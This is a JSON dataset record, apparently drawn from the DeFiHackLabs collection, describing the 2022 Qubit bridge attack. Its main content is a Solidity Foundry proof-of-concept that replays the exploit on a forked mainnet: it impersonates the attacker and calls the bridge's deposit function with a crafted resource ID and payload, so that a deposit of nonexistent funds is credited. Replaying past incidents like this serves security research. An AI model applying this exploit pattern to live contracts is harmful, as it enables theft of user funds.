@@ -1,0 +1,22 @@
+{
+  "id": "defihack_20220101_qubit",
+  "slug": "qubit_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "Qubit",
+  "attack_date": "2022-01-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Qubit - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity 0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\ninterface IQBridge {\n    function deposit(uint8 destinationDomainID, bytes32 resourceID, bytes calldata data) external payable;\n}\n\ninterface IQBridgeHandler {\n    // mapping(address => bool) public contractWhitelist;\n    function resourceIDToTokenContractAddress(\n        bytes32\n    ) external returns (address);\n    function contractWhitelist(\n        address\n    ) external returns (bool);\n    function deposit(bytes32 resourceID, address depositer, bytes calldata data) external;\n}\n\ncontract ContractTest is Test {\n    CheatCodes cheat = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n    address attacker = 0xD01Ae1A708614948B2B5e0B7AB5be6AFA01325c7;\n    address QBridge = 0x20E5E35ba29dC3B540a1aee781D0814D5c77Bce6;\n    address QBridgeHandler = 0x17B7163cf1Dbd286E262ddc68b553D899B93f526;\n\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        cheats.createSelectFork(\"mainnet\", 14_090_169); //fork mainnet at block 14090169\n    }\n\n    function testExploit() public {\n        cheat.startPrank(attacker);\n        // emit log_named_uint(\n        //   \"Before exploiting, attacker OP Balance:\",\n        //   op.balanceOf(0x0A0805082EA0fc8bfdCc6218a986efda6704eFE5)\n        // );\n        bytes32 resourceID = hex\"00000000000000000000002f422fe9ea622049d6f73f81a906b9b8cff03b7f01\";\n        bytes memory data =\n            hex\"000000000000000000000000000000000000000000000000000000000000006900000000000000000000000000000000000000000000000a4cc799563c380000000000000000000000000000d01ae1a708614948b2b5e0b7ab5be6afa01325c7\";\n        uint256 option;\n        uint256 amount;\n        (option, amount) = abi.decode(data, (uint256, uint256));\n        emit log_named_uint(\"option\", option);\n        emit log_named_uint(\"amount\", amount);\n        // which calls in turn:\n        // IQBridgeHandler(QBridgeHandler).deposit(resourceID, attacker, data);\n        emit log_named_address(\n            \"contractAddress\", IQBridgeHandler(QBridgeHandler).resourceIDToTokenContractAddress(resourceID)\n        );\n        emit log_named_uint(\n            \"is 0 address whitelisted\", IQBridgeHandler(QBridgeHandler).contractWhitelist(address(0)) ? 1 : 0\n        );\n\n        IQBridge(QBridge).deposit(1, resourceID, data);\n\n        // cheats.createSelectFork(\"bsc\", 14742311); //fork mainnet at block 14742311\n    }\n\n    receive() external payable {}\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2022-01/Qubit_exp.sol",
+    "is_unlisted": true
+  }
+}
